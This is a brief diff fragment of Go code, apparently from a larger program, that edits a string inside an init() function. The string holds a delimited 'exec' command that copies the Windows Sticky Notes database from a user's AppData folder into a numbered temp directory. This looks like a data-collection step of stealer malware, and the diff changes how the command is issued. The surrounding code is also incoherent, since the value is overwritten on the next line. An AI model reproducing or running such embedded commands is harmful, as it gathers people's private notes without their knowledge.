@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\StickyNotes.snt /y %temp%\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`cd c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\&&copy StickyNotes.snt /y %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
